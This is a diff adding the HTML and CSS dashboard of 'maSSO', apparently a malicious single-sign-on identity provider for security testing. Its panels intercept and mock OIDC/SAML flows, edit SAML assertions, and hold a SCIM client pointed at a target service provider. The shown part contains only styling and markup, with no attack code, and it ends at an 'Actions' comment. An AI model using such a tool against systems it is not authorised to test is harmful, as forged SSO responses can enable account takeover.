@@ -1,0 +1,3448 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <title>maSSO - Malicious Auth Single-Sign-On</title>
+    <link rel="icon" type="image/png" href="/dashboard/masso-logo.png">
+    <link rel="apple-touch-icon" href="/dashboard/masso-logo.png">
+    <style>
+        :root {
+            --bg: #0d0b08;
+            --surface: #1a1710;
+            --surface2: #242019;
+            --border: #35302a;
+            --text: #fcf3e2;
+            --text-dim: #a39a8b;
+            --accent: #fe9832;
+            --accent-dim: #fe983225;
+            --danger: #e05252;
+            --danger-dim: #e0525220;
+            --green: #66bb6a;
+            --green-dim: #66bb6a20;
+            --yellow: #f8b572;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Inter', system-ui, -apple-system, sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        /* ── Top bar ── */
+        .topbar {
+            display: flex;
+            align-items: center;
+            gap: 16px;
+            padding: 12px 24px;
+            background: var(--surface);
+            border-bottom: 1px solid var(--border);
+            flex-shrink: 0;
+        }
+
+        .topbar .topbar-logo {
+            height: 40px;
+            width: auto;
+            object-fit: contain;
+            flex-shrink: 0;
+            border-radius: 8px;
+        }
+
+        .topbar .title {
+            font-size: 18px;
+            font-weight: 700;
+        }
+
+        .topbar .title span {
+            color: var(--accent);
+        }
+
+        .topbar .pill {
+            font-size: 11px;
+            padding: 4px 10px;
+            border-radius: 20px;
+            background: var(--danger-dim);
+            color: var(--danger);
+            font-weight: 600;
+            letter-spacing: .3px;
+        }
+
+        .tunnel-info {
+            display: none;
+            align-items: center;
+            gap: 8px;
+            padding: 4px 12px;
+            background: var(--accent-dim);
+            border: 1px solid var(--accent);
+            color: var(--accent);
+            border-radius: 20px;
+            font-size: 11px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all .2s;
+        }
+
+        .tunnel-info:hover {
+            background: var(--accent);
+            color: #000;
+        }
+
+        /* ── Intercept alert badge ── */
+        .intercept-alert {
+            display: none;
+            align-items: center;
+            gap: 8px;
+            padding: 5px 14px;
+            border-radius: 20px;
+            background: var(--danger);
+            color: #fff;
+            font-size: 12px;
+            font-weight: 700;
+            cursor: pointer;
+            animation: intercept-pulse 1.5s ease-in-out infinite;
+            margin-left: auto;
+            user-select: none;
+        }
+
+        .intercept-alert.visible {
+            display: flex;
+        }
+
+        .intercept-alert .alert-dot {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #fff;
+            animation: dot-blink .8s ease-in-out infinite alternate;
+        }
+
+        @keyframes intercept-pulse {
+
+            0%,
+            100% {
+                box-shadow: 0 0 0 0 rgba(239, 68, 68, .5);
+            }
+
+            50% {
+                box-shadow: 0 0 0 8px rgba(239, 68, 68, 0);
+            }
+        }
+
+        @keyframes dot-blink {
+            from {
+                opacity: 1;
+            }
+
+            to {
+                opacity: .3;
+            }
+        }
+
+        .notif-prompt {
+            display: none;
+            align-items: center;
+            justify-content: space-between;
+            gap: 12px;
+            padding: 8px 24px;
+            background: var(--surface2);
+            border-bottom: 1px solid var(--border);
+            font-size: 12px;
+            color: var(--text-dim);
+        }
+
+        .notif-prompt.visible {
+            display: flex;
+        }
+
+        .notif-prompt .notif-prompt-text {
+            flex: 1;
+        }
+
+        .notif-prompt .notif-prompt-actions {
+            display: flex;
+            gap: 8px;
+            flex-shrink: 0;
+        }
+
+        /* ── Toast notifications ── */
+        .toast-container {
+            position: fixed;
+            bottom: 24px;
+            right: 24px;
+            z-index: 2000;
+            display: flex;
+            flex-direction: column-reverse;
+            gap: 8px;
+            pointer-events: none;
+        }
+
+        .toast {
+            pointer-events: auto;
+            padding: 10px 16px;
+            border-radius: 8px;
+            font-size: 13px;
+            color: #fff;
+            background: var(--surface);
+            border: 1px solid var(--border);
+            box-shadow: 0 4px 20px rgba(0, 0, 0, .4);
+            animation: toast-in .25s ease-out;
+            max-width: 380px;
+        }
+
+        .toast.success {
+            border-left: 3px solid var(--green);
+            color: var(--green);
+        }
+
+        .toast.error {
+            border-left: 3px solid var(--danger);
+            color: var(--danger);
+        }
+
+        .toast.info {
+            border-left: 3px solid var(--accent);
+            color: var(--text);
+        }
+
+        .toast.fade-out {
+            animation: toast-out .25s ease-in forwards;
+        }
+
+        @keyframes toast-in {
+            from {
+                opacity: 0;
+                transform: translateY(12px);
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        @keyframes toast-out {
+            from {
+                opacity: 1;
+            }
+
+            to {
+                opacity: 0;
+                transform: translateY(8px);
+            }
+        }
+
+        /* ── Main layout ── */
+        .main {
+            display: flex;
+            flex: 1;
+            overflow: hidden;
+        }
+
+        /* ── Left panel ── */
+        .left-panel {
+            flex: 1;
+            min-width: 300px;
+            display: flex;
+            flex-direction: column;
+            background: var(--surface);
+        }
+
+        .panel-tabs {
+            display: flex;
+            border-bottom: 1px solid var(--border);
+            flex-shrink: 0;
+        }
+
+        .panel-tab {
+            flex: 1;
+            padding: 12px 16px;
+            text-align: center;
+            font-size: 13px;
+            font-weight: 600;
+            color: var(--text-dim);
+            cursor: pointer;
+            border: none;
+            background: transparent;
+            border-bottom: 2px solid transparent;
+            transition: all .15s;
+        }
+
+        .panel-tab:hover {
+            color: var(--text);
+        }
+
+        .panel-tab.active {
+            color: var(--accent);
+            border-bottom-color: var(--accent);
+        }
+
+        .panel-content {
+            display: none;
+            flex: 1;
+            overflow-y: auto;
+            padding: 20px;
+        }
+
+        .panel-content.active {
+            display: block;
+        }
+
+        /* ── Resize handle ── */
+        .resize-handle {
+            width: 5px;
+            cursor: col-resize;
+            background: var(--border);
+            flex-shrink: 0;
+            display: none;
+            transition: background .15s;
+        }
+
+        .resize-handle:hover,
+        .resize-handle.active {
+            background: var(--accent);
+        }
+
+        .resize-handle.visible {
+            display: block;
+        }
+
+        /* ── Right panel (intercepts + mock) ── */
+        .right-panel {
+            width: 480px;
+            display: none;
+            flex-direction: column;
+            overflow: hidden;
+            flex-shrink: 0;
+        }
+
+        .right-panel.visible {
+            display: flex;
+        }
+
+        .right-header {
+            padding: 16px 24px;
+            border-bottom: 1px solid var(--border);
+            font-size: 15px;
+            font-weight: 600;
+            color: var(--accent);
+            background: var(--surface);
+            flex-shrink: 0;
+        }
+
+        .flows {
+            flex: 1;
+            overflow-y: auto;
+            padding: 16px 24px;
+        }
+
+        /* ── Shared components ── */
+        h3 {
+            font-size: 14px;
+            font-weight: 600;
+            color: var(--accent);
+            margin-bottom: 12px;
+        }
+
+        table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+
+        th {
+            text-align: left;
+            padding: 8px 10px;
+            font-size: 11px;
+            color: var(--text-dim);
+            text-transform: uppercase;
+            letter-spacing: .4px;
+            border-bottom: 1px solid var(--border);
+        }
+
+        td {
+            padding: 10px;
+            font-size: 13px;
+            border-bottom: 1px solid var(--border);
+        }
+
+        tr:hover td {
+            background: var(--surface2);
+        }
+
+        select,
+        input,
+        textarea {
+            background: var(--surface2);
+            color: var(--text);
+            border: 1px solid var(--border);
+            padding: 8px 10px;
+            border-radius: 6px;
+            font-size: 13px;
+            outline: none;
+            transition: border .15s;
+        }
+
+        select:focus,
+        input:focus,
+        textarea:focus {
+            border-color: var(--accent);
+        }
+
+        .btn {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            padding: 7px 14px;
+            font-size: 12px;
+            font-weight: 600;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: all .15s;
+        }
+
+        .btn-primary {
+            background: var(--accent);
+            color: #000;
+        }
+
+        .btn-primary:hover {
+            opacity: .85;
+        }
+
+        .btn-danger {
+            background: var(--danger);
+            color: #fff;
+        }
+
+        .btn-danger:hover {
+            opacity: .85;
+        }
+
+        .btn-ghost {
+            background: transparent;
+            color: var(--text-dim);
+            border: 1px solid var(--border);
+        }
+
+        .btn-ghost:hover {
+            color: var(--text);
+            border-color: var(--text-dim);
+        }
+
+        .btn-sm {
+            padding: 5px 10px;
+            font-size: 11px;
+        }
+
+        /* ── Endpoint category headers ── */
+        .category-header td {
+            font-size: 11px;
+            font-weight: 700;
+            color: var(--accent);
+            padding: 14px 10px 6px;
+            background: var(--surface2);
+            border-bottom: 1px solid var(--border);
+            letter-spacing: .4px;
+            text-transform: uppercase;
+        }
+
+        /* ── Intercepted flow cards + mock editor ── */
+        .req-card {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-left: 3px solid var(--accent);
+            padding: 16px;
+            margin-bottom: 12px;
+            border-radius: 8px;
+        }
+
+        .req-card h4 {
+            font-size: 13px;
+            margin-bottom: 4px;
+        }
+
+        .req-card .req-id {
+            font-size: 11px;
+            color: var(--text-dim);
+            margin-bottom: 8px;
+        }
+
+        .req-card textarea,
+        .req-card pre {
+            width: 100%;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 12px;
+            margin: 8px 0;
+        }
+
+        .req-card textarea {
+            height: auto;
+        }
+
+        .req-card pre {
+            background: var(--bg);
+            border: 1px solid var(--border);
+            border-radius: 6px;
+            padding: 12px;
+            max-height: 220px;
+            overflow: auto;
+            white-space: pre-wrap;
+            word-break: break-all;
+            color: var(--text-dim);
+        }
+
+        /* ── User Management ── */
+        .user-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(320px, 1fr));
+            gap: 12px;
+        }
+
+        .user-card {
+            background: var(--surface2);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 16px 18px;
+            display: flex;
+            gap: 14px;
+            align-items: flex-start;
+            transition: border-color .15s;
+            position: relative;
+        }
+
+        .user-card:hover {
+            border-color: var(--accent);
+        }
+
+        .user-avatar {
+            width: 40px;
+            height: 40px;
+            border-radius: 10px;
+            background: var(--accent-dim);
+            color: var(--accent);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 14px;
+            font-weight: 700;
+            flex-shrink: 0;
+            letter-spacing: .5px;
+        }
+
+        .user-avatar.admin-avatar {
+            background: var(--accent);
+            color: #000;
+        }
+
+        .user-info {
+            flex: 1;
+            min-width: 0;
+        }
+
+        .user-info .user-name {
+            font-size: 14px;
+            font-weight: 600;
+            color: var(--text);
+            margin-bottom: 2px;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .user-info .user-username {
+            font-size: 12px;
+            color: var(--text-dim);
+            font-family: 'JetBrains Mono', monospace;
+            margin-bottom: 6px;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .user-meta {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 6px;
+            align-items: center;
+        }
+
+        .badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            padding: 2px 8px;
+            border-radius: 10px;
+            font-size: 10px;
+            font-weight: 600;
+            letter-spacing: .3px;
+            text-transform: uppercase;
+        }
+
+        .badge-admin {
+            background: var(--accent-dim);
+            color: var(--accent);
+        }
+
+        .badge-role {
+            background: var(--surface);
+            color: var(--text-dim);
+        }
+
+        .badge-email {
+            background: var(--green-dim);
+            color: var(--green);
+        }
+
+        .badge-email-no {
+            background: var(--surface);
+            color: var(--text-dim);
+        }
+
+        .user-actions {
+            display: flex;
+            gap: 2px;
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            opacity: 0;
+            transition: opacity .15s;
+        }
+
+        .user-card:hover .user-actions {
+            opacity: 1;
+        }
+
+        .icon-btn {
+            width: 30px;
+            height: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            background: transparent;
+            color: var(--text-dim);
+            transition: all .15s;
+        }
+
+        .icon-btn:hover {
+            background: var(--surface);
+            color: var(--text);
+        }
+
+        .icon-btn.icon-danger:hover {
+            background: var(--danger-dim);
+            color: var(--danger);
+        }
+
+        .icon-btn svg {
+            width: 15px;
+            height: 15px;
+        }
+
+        /* ── Modal ── */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, .7);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .modal-overlay.open {
+            display: flex;
+        }
+
+        .modal {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-radius: 14px;
+            width: 520px;
+            max-height: 90vh;
+            overflow-y: auto;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, .5);
+        }
+
+        .modal-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px 24px;
+            border-bottom: 1px solid var(--border);
+        }
+
+        .modal-header h3 {
+            margin: 0;
+            font-size: 16px;
+        }
+
+        .modal-close {
+            background: none;
+            border: none;
+            color: var(--text-dim);
+            font-size: 20px;
+            cursor: pointer;
+            padding: 4px;
+        }
+
+        .modal-close:hover {
+            color: var(--text);
+        }
+
+        .modal-body {
+            padding: 24px;
+        }
+
+        .modal-footer {
+            display: flex;
+            justify-content: flex-end;
+            gap: 10px;
+            padding: 16px 24px;
+            border-top: 1px solid var(--border);
+        }
+
+        .form-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 14px;
+        }
+
+        .form-group {
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+        }
+
+        .form-group.full {
+            grid-column: 1 / -1;
+        }
+
+        .form-group label {
+            font-size: 12px;
+            color: var(--text-dim);
+            font-weight: 500;
+        }
+
+        .form-group input[type=text],
+        .form-group input[type=password] {
+            width: 100%;
+        }
+
+        .checkbox-row {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding: 6px 0;
+        }
+
+        .checkbox-row input[type=checkbox] {
+            width: 16px;
+            height: 16px;
+            accent-color: var(--accent);
+        }
+
+        .checkbox-row label {
+            font-size: 13px;
+            color: var(--text);
+            cursor: pointer;
+        }
+
+        .empty-state {
+            text-align: center;
+            padding: 40px 20px;
+            color: var(--text-dim);
+        }
+
+        .empty-state .icon {
+            font-size: 32px;
+            margin-bottom: 8px;
+            opacity: .5;
+        }
+
+        /* ── Flow Log ── */
+        .flow-toolbar {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 12px;
+        }
+
+        .flow-toolbar .flow-count {
+            font-size: 12px;
+            color: var(--text-dim);
+        }
+
+        .flow-table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+
+        .flow-table th {
+            text-align: left;
+            padding: 6px 10px;
+            font-size: 10px;
+            color: var(--text-dim);
+            text-transform: uppercase;
+            letter-spacing: .4px;
+            border-bottom: 1px solid var(--border);
+            position: sticky;
+            top: 0;
+            background: var(--surface);
+            z-index: 1;
+        }
+
+        .flow-table td {
+            padding: 7px 10px;
+            font-size: 12px;
+            border-bottom: 1px solid var(--border);
+            cursor: pointer;
+            white-space: nowrap;
+        }
+
+        .flow-table tr.flow-row:hover td {
+            background: var(--surface2);
+        }
+
+        .flow-method {
+            font-weight: 700;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+        }
+
+        .flow-method.GET {
+            color: var(--green);
+        }
+
+        .flow-method.POST {
+            color: var(--yellow);
+        }
+
+        .flow-path {
+            font-family: 'JetBrains Mono', monospace;
+        }
+
+        .flow-mode-badge {
+            display: inline-block;
+            padding: 2px 8px;
+            border-radius: 10px;
+            font-size: 10px;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: .3px;
+        }
+
+        .flow-mode-badge.passthrough {
+            background: var(--green-dim);
+            color: var(--green);
+        }
+
+        .flow-mode-badge.mock {
+            background: var(--accent-dim);
+            color: var(--accent);
+        }
+
+        .flow-mode-badge.intercept,
+        .flow-mode-badge.intercept-response {
+            background: var(--danger-dim);
+            color: var(--danger);
+        }
+
+        .flow-status {
+            font-weight: 700;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+        }
+
+        .flow-status.s2xx {
+            color: var(--green);
+        }
+
+        .flow-status.s3xx {
+            color: var(--yellow);
+        }
+
+        .flow-status.s4xx,
+        .flow-status.s5xx {
+            color: var(--danger);
+        }
+
+        .flow-detail {
+            display: none;
+            background: var(--bg);
+            border-bottom: 1px solid var(--border);
+        }
+
+        .flow-detail.open {
+            display: table-row;
+        }
+
+        .flow-detail td {
+            padding: 12px 16px;
+            cursor: default;
+            white-space: normal;
+        }
+
+        .flow-detail-inner {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+
+        .flow-detail-inner label {
+            display: block;
+            font-size: 11px;
+            font-weight: 600;
+            color: var(--text-dim);
+            margin-bottom: 4px;
+        }
+
+        .flow-detail-inner pre {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-radius: 6px;
+            padding: 10px;
+            font-size: 11px;
+            font-family: 'JetBrains Mono', monospace;
+            max-height: 300px;
+            overflow: auto;
+            white-space: pre-wrap;
+            word-break: break-all;
+            color: var(--text-dim);
+            margin: 0;
+        }
+
+        /* ── Assertion Editor (split-pane) ── */
+        .assertion-editor {
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            margin-bottom: 12px;
+            overflow: hidden;
+        }
+
+        .assertion-editor-header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 8px 12px;
+            background: var(--surface2);
+            border-bottom: 1px solid var(--border);
+        }
+
+        .assertion-editor-header h5 {
+            font-size: 11px;
+            text-transform: uppercase;
+            color: var(--accent);
+            margin: 0;
+            letter-spacing: .5px;
+        }
+
+        .assertion-split {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            min-height: 320px;
+        }
+
+        .assertion-form-pane {
+            padding: 12px;
+            background: var(--surface2);
+            border-right: 1px solid var(--border);
+            overflow-y: auto;
+        }
+
+        .assertion-xml-pane {
+            display: flex;
+            flex-direction: column;
+            background: var(--bg);
+        }
+
+        .assertion-xml-pane label {
+            font-size: 10px;
+            font-weight: 600;
+            color: var(--text-dim);
+            padding: 6px 10px 4px;
+            text-transform: uppercase;
+            letter-spacing: .3px;
+            border-bottom: 1px solid var(--border);
+        }
+
+        .assertion-xml-pane textarea {
+            flex: 1;
+            border: none;
+            border-radius: 0;
+            background: var(--bg);
+            color: var(--text);
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+            line-height: 1.5;
+            padding: 8px 10px;
+            resize: none;
+            min-height: 300px;
+        }
+
+        .assertion-xml-pane textarea:focus {
+            outline: none;
+            box-shadow: inset 2px 0 0 var(--accent);
+        }
+
+        .config-row {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 8px;
+        }
+
+        .config-row label {
+            font-size: 11px;
+            color: var(--text-dim);
+            min-width: 80px;
+        }
+
+        .config-row input,
+        .config-row select {
+            flex: 1;
+            font-size: 11px;
+            padding: 5px 7px;
+            background: var(--surface);
+            border: 1px solid var(--border);
+            color: var(--text);
+            border-radius: 4px;
+        }
+
+        .assertion-section {
+            margin-bottom: 12px;
+            padding-bottom: 10px;
+            border-bottom: 1px solid var(--border);
+        }
+
+        .assertion-section:last-child {
+            border-bottom: none;
+            margin-bottom: 0;
+        }
+
+        .assertion-section-title {
+            font-size: 10px;
+            text-transform: uppercase;
+            letter-spacing: .4px;
+            color: var(--text-dim);
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        .attr-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr 100px 28px;
+            gap: 6px;
+            margin-bottom: 5px;
+            align-items: center;
+        }
+
+        .attr-row input {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+            padding: 5px 6px;
+        }
+
+        .attr-row select {
+            font-size: 10px;
+            padding: 4px 3px;
+            background: var(--surface2);
+            border: 1px solid var(--border);
+            color: var(--text);
+            border-radius: 4px;
+        }
+
+        .attr-format-custom {
+            display: none;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 10px;
+            padding: 4px 5px;
+            width: 100%;
+            margin-top: 3px;
+        }
+
+        .attr-actions {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 10px;
+            padding-top: 10px;
+            border-top: 1px solid var(--border);
+        }
+
+        /* ── SAML Settings tab ── */
+        .saml-settings-section {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 14px;
+            margin-bottom: 14px;
+        }
+
+        .saml-settings-section h4 {
+            font-size: 11px;
+            text-transform: uppercase;
+            letter-spacing: .5px;
+            color: var(--accent);
+            margin-bottom: 12px;
+        }
+
+        .saml-settings-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+        }
+
+        .saml-settings-grid .full-width {
+            grid-column: 1 / -1;
+        }
+
+        .saml-field {
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+        }
+
+        .saml-field label {
+            font-size: 11px;
+            font-weight: 600;
+            color: var(--text-dim);
+        }
+
+        .saml-field input[type=text],
+        .saml-field input[type=number],
+        .saml-field select {
+            padding: 7px 8px;
+            background: var(--surface2);
+            border: 1px solid var(--border);
+            color: var(--text);
+            border-radius: 4px;
+            font-size: 12px;
+        }
+
+        .saml-field .hint {
+            font-size: 10px;
+            color: var(--text-dim);
+            opacity: .7;
+        }
+
+        .toggle-row {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding: 6px 0;
+        }
+
+        .toggle-row label {
+            font-size: 12px;
+            color: var(--text);
+            cursor: pointer;
+        }
+
+        .toggle-row input[type=checkbox] {
+            width: 15px;
+            height: 15px;
+            accent-color: var(--accent);
+            cursor: pointer;
+        }
+    </style>
+</head>
+
+<body>
+
+    <!-- ── Top Bar ── -->
+    <div class="topbar">
+        <img class="topbar-logo" src="/dashboard/masso-logo.png" alt="maSSO" />
+        <div class="title"><span style="color:var(--accent);font-weight:800;letter-spacing:.5px;">maSSO</span> <span
+                style="color:var(--text-dim);font-weight:400;font-size:13px;">Malicious Auth Single-Sign-On</span></div>
+        <div class="pill" id="mode-pill">OIDC IdP</div>
+        <div class="tunnel-info" id="tunnel-info" onclick="copyTunnelUrl()" title="Click to copy tunnel URL">
+            <span style="opacity:0.6;font-size:10px;">PUBLIC URL:</span>
+            <span id="tunnel-url">Loading...</span>
+        </div>
+        <div class="intercept-alert" id="intercept-alert" onclick="openSidePanel()"
+            title="Click to view intercepted requests">
+            <span class="alert-dot"></span>
+            <span id="intercept-alert-text">1 request waiting</span>
+        </div>
+        <button type="button" class="btn btn-ghost btn-sm" id="notif-mute-btn" style="display:none;font-size:11px;"
+            title="Control desktop notifications for pending intercepts" aria-label="Control intercept notifications">Mute</button>
+        <button class="btn btn-ghost btn-sm" id="toggle-intercepts" onclick="toggleInterceptPanel()"
+            style="margin-left:auto;">Intercepted Flows &#9656;</button>
+    </div>
+
+    <div class="notif-prompt" id="notif-prompt" role="region" aria-label="Browser notifications">
+        <span class="notif-prompt-text">Get a <strong>desktop notification</strong> when an intercept is waiting
+            (optional - uses the
+            <a href="https://developer.mozilla.org/en-US/docs/Web/API/Notification" target="_blank" rel="noopener"
+                style="color:var(--accent);">Notification API</a>).</span>
+        <div class="notif-prompt-actions">
+            <button type="button" class="btn btn-primary btn-sm" id="notif-prompt-enable">Enable</button>
+            <button type="button" class="btn btn-ghost btn-sm" id="notif-prompt-dismiss">No thanks</button>
+        </div>
+    </div>
+
+    <!-- ── Main Layout ── -->
+    <div class="main">
+
+        <!-- ── Left Panel ── -->
+        <div class="left-panel">
+            <div class="panel-tabs">
+                <button class="panel-tab active" data-panel="endpoints">Endpoints</button>
+                <button class="panel-tab" data-panel="flowlog">Flow Log</button>
+                <button class="panel-tab" data-panel="users">Users</button>
+                <button class="panel-tab" data-panel="saml" id="tab-saml" style="display:none;"
+                    onclick="loadSAMLTab()">Settings</button>
+                <button class="panel-tab" data-panel="oidc-settings" id="tab-oidc-settings" style="display:none;"
+                    onclick="loadOIDCTab()">Settings</button>
+                <button class="panel-tab" data-panel="scim" id="tab-scim" style="display:none;">SCIM</button>
+            </div>
+
+            <!-- Endpoints Tab -->
+            <div class="panel-content active" id="panel-endpoints">
+                <h3>Endpoint Modes</h3>
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Path</th>
+                            <th style="width:200px;">Mode</th>
+                            <th style="width:100px;">Actions</th>
+                        </tr>
+                    </thead>
+                    <tbody id="config-body"></tbody>
+                </table>
+            </div>
+
+            <!-- Flow Log Tab -->
+            <div class="panel-content" id="panel-flowlog">
+                <div class="flow-toolbar">
+                    <h3 style="margin:0;" id="flow-log-title">Protocol Flow Log</h3>
+                    <div style="display:flex;align-items:center;gap:10px;">
+                        <span class="flow-count" id="flow-count">0 entries</span>
+                        <button class="btn btn-ghost btn-sm" onclick="clearFlowLog()">Clear</button>
+                    </div>
+                </div>
+                <table class="flow-table">
+                    <thead>
+                        <tr>
+                            <th style="width:160px;">Time</th>
+                            <th style="width:50px;">Method</th>
+                            <th>Path</th>
+                            <th style="width:90px;">Mode</th>
+                            <th style="width:50px;">Status</th>
+                            <th style="width:60px;">Duration</th>
+                        </tr>
+                    </thead>
+                    <tbody id="flowlog-body"></tbody>
+                </table>
+                <div class="empty-state" id="flowlog-empty">
+                    No OIDC traffic yet.<br>
+                    <span style="font-size:12px;">Trigger an OIDC flow and every endpoint interaction will appear here
+                        in real time.</span>
+                </div>
+            </div>
+
+            <!-- Users Tab -->
+            <div class="panel-content" id="panel-users">
+                <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:16px;">
+                    <h3 style="margin:0;">Identity Store</h3>
+                    <button class="btn btn-primary" onclick="openUserModal()">+ Add User</button>
+                </div>
+                <div class="user-grid" id="users-grid"></div>
+                <div class="empty-state" id="users-empty" style="display:none;">
+                    No users configured. Add one to get started.
+                </div>
+            </div>
+
+
+            <!-- SCIM Tab -->
+            <div class="panel-content" id="panel-scim" style="overflow-y:auto;">
+                <h3 style="margin-bottom:12px;">SCIM Client</h3>
+
+                <!-- Connection -->
+                <div
+                    style="margin-bottom:16px;padding:10px 12px;background:var(--surface);border-radius:8px;border:1px solid var(--border);">
+                    <div style="display:flex;flex-wrap:wrap;gap:8px;align-items:center;margin-bottom:8px;">
+                        <label style="font-size:11px;color:var(--text-dim);">Base URL</label>
+                        <input id="scim-base-url-input" type="text" placeholder="https://target/scim/v2"
+                            style="flex:1;min-width:200px;font-size:12px;font-family:'SF Mono',Menlo,Consolas,monospace;">
+                        <button class="btn btn-ghost btn-sm" onclick="scimSaveBaseURL()"
+                            style="font-size:11px;">Save</button>
+                        <span style="flex:0;"></span>
+                        <button class="btn btn-primary btn-sm" onclick="scimImportUsers()">Import SP Users</button>
+                    </div>
+                    <div style="display:flex;gap:8px;align-items:center;">
+                        <label style="font-size:11px;color:var(--text-dim);">Auth</label>
+                        <code id="scim-auth-info"
+                            style="font-size:12px;color:var(--text);word-break:break-all;">-</code>
+                    </div>
+                </div>
+
+                <!-- Endpoint Selector -->
+                <div style="margin-bottom:12px;">
+                    <label style="font-size:12px;color:var(--text-dim);margin-bottom:4px;display:block;">SCIM
+                        Endpoint</label>
+                    <select id="scim-endpoint" style="width:100%;" onchange="scimEndpointChanged()">
+                        <optgroup label="Discovery">
+                            <option value="GET /ServiceProviderConfig">GET /ServiceProviderConfig</option>
+                            <option value="GET /Schemas">GET /Schemas</option>
+                            <option value="GET /ResourceTypes">GET /ResourceTypes</option>
+                        </optgroup>
+                        <optgroup label="Users">
+                            <option value="GET /Users" selected>GET /Users</option>
+                            <option value="GET /Users/{id}">GET /Users/{id}</option>
+                            <option value="POST /Users">POST /Users</option>
+                            <option value="PUT /Users/{id}">PUT /Users/{id}</option>
+                            <option value="PATCH /Users/{id}">PATCH /Users/{id}</option>
+                            <option value="DELETE /Users/{id}">DELETE /Users/{id}</option>
+                        </optgroup>
+                        <optgroup label="Groups">
+                            <option value="GET /Groups">GET /Groups</option>
+                            <option value="GET /Groups/{id}">GET /Groups/{id}</option>
+                            <option value="POST /Groups">POST /Groups</option>
+                            <option value="PATCH /Groups/{id}">PATCH /Groups/{id}</option>
+                            <option value="DELETE /Groups/{id}">DELETE /Groups/{id}</option>
+                        </optgroup>
+                        <optgroup label="Bulk / Search">
+                            <option value="POST /Bulk">POST /Bulk</option>
+                            <option value="GET /Users?filter=">GET /Users?filter=...</option>
+                        </optgroup>
+                    </select>
+                </div>
+
+                <!-- Filter expression (shown when filter endpoint selected) -->
+                <div id="scim-filter-row" style="margin-bottom:12px;display:none;">
+                    <label style="font-size:12px;color:var(--text-dim);margin-bottom:4px;display:block;">Filter
+                        Expression</label>
+                    <input id="scim-filter-input" type="text" placeholder='userName eq "admin"'
+                        style="width:100%;font-family:'SF Mono',Menlo,Consolas,monospace;font-size:12px;">
+                </div>
+
+                <!-- Resource ID + User Selector (shown when {id} in path) -->
+                <div id="scim-id-row" style="margin-bottom:12px;display:none;">
+                    <label style="font-size:12px;color:var(--text-dim);margin-bottom:4px;display:block;">Resource ID
+                        <span style="color:var(--text-dim);">(replaces <code>{id}</code> in path)</span></label>
+                    <div style="display:flex;gap:6px;align-items:center;">
+                        <input id="scim-resource-id" type="text" placeholder="e.g. u-001" style="flex:1;">
+                        <select id="scim-user-select" style="max-width:260px;font-size:12px;"
+                            onchange="scimUserSelected()">
+                            <option value=""> - pick imported user - </option>
+                        </select>
+                    </div>
+                </div>
+
+                <!-- Full raw HTTP request editor -->
+                <label style="font-size:12px;color:var(--text-dim);margin-bottom:4px;display:block;">Raw HTTP
+                    Request</label>
+                <textarea id="scim-body" placeholder="Raw HTTP request will appear here..."
+                    style="width:100%;box-sizing:border-box;min-height:80px;font-family:'SF Mono',Menlo,Consolas,monospace;font-size:12px;line-height:1.5;resize:none;overflow-y:hidden;white-space:pre;"></textarea>
+
+                <!-- Actions -->
